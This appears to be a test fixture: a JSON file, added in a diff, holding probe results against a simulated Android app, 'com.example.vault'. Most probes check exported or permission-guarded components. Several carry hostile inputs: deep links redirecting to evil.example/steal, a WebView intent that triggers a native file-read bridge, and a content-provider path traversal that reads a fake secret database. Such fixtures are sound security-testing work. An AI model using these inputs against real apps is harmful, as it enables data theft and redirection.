@@ -1,0 +1,281 @@
+{
+  "package": "com.example.vault",
+  "device": "testbed (simulated device)",
+  "probes": [
+    {
+      "key": "start_activity|com.example.vault.ExportedTransferActivity",
+      "result": {
+        "ran": true,
+        "started": true,
+        "denied": false,
+        "denial_reason": "",
+        "foreground": "com.example.vault/com.example.vault.ExportedTransferActivity",
+        "rows": null,
+        "data": null,
+        "logcat": [
+          "I/vault  : TRANSFER performed 999999 attacker@evil.example wipe https://evil.example/steal"
+        ],
+        "raw": "I/vault  : TRANSFER performed 999999 attacker@evil.example wipe https://evil.example/steal",
+        "error": null
+      }
+    },
+    {
+      "key": "start_activity|com.example.vault.GuardedTransferActivity",
+      "result": {
+        "ran": true,
+        "started": false,
+        "denied": true,
+        "denial_reason": "Permission Denial: requires com.example.vault.permission.INTERNAL",
+        "foreground": null,
+        "rows": null,
+        "data": null,
+        "logcat": [],
+        "raw": "java.lang.SecurityException",
+        "error": null
+      }
+    },
+    {
+      "key": "start_activity|com.example.vault.DeepLinkActivity",
+      "result": {
+        "ran": true,
+        "started": true,
+        "denied": false,
+        "denial_reason": "",
+        "foreground": "com.example.vault/com.example.vault.DeepLinkActivity",
+        "rows": null,
+        "data": null,
+        "logcat": [
+          "I/vault  : REDIRECT opening 999999 attacker@evil.example wipe https://evil.example/steal"
+        ],
+        "raw": "I/vault  : REDIRECT opening 999999 attacker@evil.example wipe https://evil.example/steal",
+        "error": null
+      }
+    },
+    {
+      "key": "start_activity|com.example.vault.AppLinkActivity",
+      "result": {
+        "ran": true,
+        "started": true,
+        "denied": false,
+        "denial_reason": "",
+        "foreground": "com.example.vault/com.example.vault.AppLinkActivity",
+        "rows": null,
+        "data": null,
+        "logcat": [
+          "W/vault  : rejected untrusted input 999999 attacker@evil.example wipe https://evil.example/steal"
+        ],
+        "raw": "W/vault  : rejected untrusted input 999999 attacker@evil.example wipe https://evil.example/steal",
+        "error": null
+      }
+    },
+    {
+      "key": "start_activity|com.example.vault.WebActivity",
+      "result": {
+        "ran": true,
+        "started": true,
+        "denied": false,
+        "denial_reason": "",
+        "foreground": "com.example.vault/com.example.vault.WebActivity",
+        "rows": null,
+        "data": null,
+        "logcat": [
+          "I/vault  : WebView loadUrl; native.readFile invoked -> SECRET_TOKEN 999999 attacker@evil.example wipe https://evil.example/steal"
+        ],
+        "raw": "I/vault  : WebView loadUrl; native.readFile invoked -> SECRET_TOKEN 999999 attacker@evil.example wipe https://evil.example/steal",
+        "error": null
+      }
+    },
+    {
+      "key": "start_service|com.example.vault.ExportedSyncService",
+      "result": {
+        "ran": true,
+        "started": true,
+        "denied": false,
+        "denial_reason": "",
+        "foreground": null,
+        "rows": null,
+        "data": null,
+        "logcat": [
+          "I/vault  : SYNC started 999999 attacker@evil.example wipe https://evil.example/steal"
+        ],
+        "raw": "I/vault  : SYNC started 999999 attacker@evil.example wipe https://evil.example/steal",
+        "error": null
+      }
+    },
+    {
+      "key": "start_service|com.example.vault.GuardedSyncService",
+      "result": {
+        "ran": true,
+        "started": false,
+        "denied": true,
+        "denial_reason": "Permission Denial: requires com.example.vault.permission.INTERNAL",
+        "foreground": null,
+        "rows": null,
+        "data": null,
+        "logcat": [],
+        "raw": "java.lang.SecurityException",
+        "error": null
+      }
+    },
+    {
+      "key": "send_broadcast|com.example.vault.CommandReceiver",
+      "result": {
+        "ran": true,
+        "started": true,
+        "denied": false,
+        "denial_reason": "",
+        "foreground": null,
+        "rows": null,
+        "data": null,
+        "logcat": [
+          "I/vault  : COMMAND executed 999999 attacker@evil.example wipe https://evil.example/steal"
+        ],
+        "raw": "I/vault  : COMMAND executed 999999 attacker@evil.example wipe https://evil.example/steal",
+        "error": null
+      }
+    },
+    {
+      "key": "send_broadcast|com.example.vault.GuardedReceiver",
+      "result": {
+        "ran": true,
+        "started": false,
+        "denied": true,
+        "denial_reason": "Permission Denial: requires com.example.vault.permission.INTERNAL",
+        "foreground": null,
+        "rows": null,
+        "data": null,
+        "logcat": [],
+        "raw": "java.lang.SecurityException",
+        "error": null
+      }
+    },
+    {
+      "key": "start_activity|com.example.vault.DeepLinkActivity|vault://open/go?next=https://evil.example/steal",
+      "result": {
+        "ran": true,
+        "started": true,
+        "denied": false,
+        "denial_reason": "",
+        "foreground": "com.example.vault/com.example.vault.DeepLinkActivity",
+        "rows": null,
+        "data": null,
+        "logcat": [
+          "I/vault  : REDIRECT opening vault://open/go?next=https://evil.example/steal"
+        ],
+        "raw": "I/vault  : REDIRECT opening vault://open/go?next=https://evil.example/steal",
+        "error": null
+      }
+    },
+    {
+      "key": "start_activity|com.example.vault.AppLinkActivity|https://vault.example/u?next=https://evil.example/steal",
+      "result": {
+        "ran": true,
+        "started": true,
+        "denied": false,
+        "denial_reason": "",
+        "foreground": "com.example.vault/com.example.vault.AppLinkActivity",
+        "rows": null,
+        "data": null,
+        "logcat": [
+          "W/vault  : rejected untrusted input https://vault.example/u?next=https://evil.example/steal"
+        ],
+        "raw": "W/vault  : rejected untrusted input https://vault.example/u?next=https://evil.example/steal",
+        "error": null
+      }
+    },
+    {
+      "key": "start_activity|com.example.vault.WebActivity|vault://web/open?next=https://evil.example/steal",
+      "result": {
+        "ran": true,
+        "started": true,
+        "denied": false,
+        "denial_reason": "",
+        "foreground": "com.example.vault/com.example.vault.WebActivity",
+        "rows": null,
+        "data": null,
+        "logcat": [
+          "I/vault  : WebView loadUrl; native.readFile invoked -> SECRET_TOKEN vault://web/open?next=https://evil.example/steal"
+        ],
+        "raw": "I/vault  : WebView loadUrl; native.readFile invoked -> SECRET_TOKEN vault://web/open?next=https://evil.example/steal",
+        "error": null
+      }
+    },
+    {
+      "key": "read_provider|content://com.example.vault.files/..%2f..%2f..%2fdatabases%2fsecret.db",
+      "result": {
+        "ran": true,
+        "started": true,
+        "denied": false,
+        "denial_reason": "",
+        "foreground": null,
+        "rows": null,
+        "data": "SECRET_TOKEN=cafebabe (databases/secret.db)\n",
+        "logcat": [],
+        "raw": "",
+        "error": null
+      }
+    },
+    {
+      "key": "read_provider|content://com.example.vault.safe/..%2f..%2f..%2fdatabases%2fsecret.db",
+      "result": {
+        "ran": true,
+        "started": false,
+        "denied": true,
+        "denial_reason": "Permission Denial: reading com.example.vault.safe requires com.example.vault.permission.INTERNAL",
+        "foreground": null,
+        "rows": null,
+        "data": null,
+        "logcat": [],
+        "raw": "",
+        "error": null
+      }
+    },
+    {
+      "key": "query_provider|content://com.example.vault.safe/items",
+      "result": {
+        "ran": true,
+        "started": false,
+        "denied": true,
+        "denial_reason": "Permission Denial: reading com.example.vault.safe requires com.example.vault.permission.INTERNAL",
+        "foreground": null,
+        "rows": null,
+        "data": null,
+        "logcat": [],
+        "raw": "",
+        "error": null
+      }
+    },
+    {
+      "key": "insert_provider|content://com.example.vault.safe/items",
+      "result": {
+        "ran": true,
+        "started": false,
+        "denied": true,
+        "denial_reason": "Permission Denial",
+        "foreground": null,
+        "rows": null,
+        "data": null,
+        "logcat": [],
+        "raw": "",
+        "error": null
+      }
+    },
+    {
+      "key": "start_activity|com.example.vault.WebActivity|vault://web/open?url=https://evil.example/steal",
+      "result": {
+        "ran": true,
+        "started": true,
+        "denied": false,
+        "denial_reason": "",
+        "foreground": "com.example.vault/com.example.vault.WebActivity",
+        "rows": null,
+        "data": null,
+        "logcat": [
+          "I/vault  : WebView loadUrl; native.readFile invoked -> SECRET_TOKEN vault://web/open?url=https://evil.example/steal"
+        ],
+        "raw": "I/vault  : WebView loadUrl; native.readFile invoked -> SECRET_TOKEN vault://web/open?url=https://evil.example/steal",
+        "error": null
+      }
+    }
+  ]
+}
